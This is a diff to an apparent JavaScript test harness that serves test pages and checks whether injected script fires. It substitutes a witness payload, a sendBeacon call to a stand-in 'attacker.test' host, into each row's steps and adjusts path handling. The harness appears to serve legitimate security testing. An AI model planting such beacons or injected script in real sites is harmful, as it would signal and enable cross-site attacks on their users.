@@ -20,7 +20,12 @@ const rows = stated.rows.filter((r) => !only.length || only.includes(r.id));
 if (only.length && rows.length !== new Set(only).size) throw new Error(`an unknown row among: ${only}`);
 
 // The witness names its row, so a late one is never another row's. It asks the attacker's server, since the page may have no opener.
-const filled = (value, id) => JSON.parse(JSON.stringify(value).replaceAll('W', `navigator.sendBeacon('http://attacker.test/fired-${id}')`));
+// In a path it is escaped, since its slashes would part it.
+const filled = (value, id) => {
+  const witness = `navigator.sendBeacon('http://attacker.test/fired-${id}')`;
+  const inPath = (step) => step.open ? { ...step, open: step.open.replace(/^[^?#]*/, (path) => path.replaceAll('W', encodeURIComponent(witness))) } : step;
+  return JSON.parse(JSON.stringify(value.map(inPath)).replaceAll('W', witness));
+};
 
 async function attacker(rows, wait) {
   const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
@@ -42,6 +47,8 @@ const steps = rows.map((r) => ({ id: r.id, steps: filled(r.steps, r.id) }));
 let done;
 const fired = new Promise((resolve) => { done = resolve; });
 const served = new Set(), all = new Set();
+/* The page that a path is of: one document stands at its name and at all below that, as a server of a single-page app has it. */
+const pageOf = (path) => /^\/([a-z-]+\.html)(?:\/.*)?$/.exec(path)?.[1];
 const server = createServer((req, res) => {
   const host = req.headers.host.split(':')[0], path = new URL(req.url, 'http://x').pathname;
   if (host === 'attacker.test' && path.startsWith('/fired-')) {
@@ -61,10 +68,11 @@ const server = createServer((req, res) => {
   res.setHeader('content-type', 'text/html; charset=utf-8');
   if (host === 'attacker.test' && path === '/') {
     res.end(`<!doctype html><script>(${attacker})(${JSON.stringify(steps).replaceAll('<', '\\u003c')}, ${STEP_WAIT})</script>`);
-  } else if (/^\/[a-z-]+\.html$/.test(path)) {
-    served.add(host + path);
-    for (const [name, value] of Object.entries(stated.headers[path.slice(1)] ?? {})) res.setHeader(name, value);
-    res.end(readFileSync(join(here, 'pages', path.slice(1))));
+  } else if (pageOf(path)) {
+    const page = pageOf(path);
+    served.add(host + page);
+    for (const [name, value] of Object.entries(stated.headers[page] ?? {})) res.setHeader(name, value);
+    res.end(readFileSync(join(here, 'pages', page)));
   } else { res.statusCode = 404; res.end(); }
 });
 await new Promise((r) => server.listen(0, '127.0.0.1', r));
@@ -85,7 +93,7 @@ for (const r of rows) {
   for (const s of r.steps) {
     if (!s.open) continue;
     const u = new URL(s.open);
-    if (!served.has(u.host + u.pathname)) throw new Error(`${r.id}: ${u.host}${u.pathname} was never asked for`);
+    if (!served.has(u.host + pageOf(u.pathname))) throw new Error(`${r.id}: ${u.host}${u.pathname} was never asked for`);
   }
   const ok = got.has(r.id) === (r.verdict === 'finding');
   wrong += !ok;
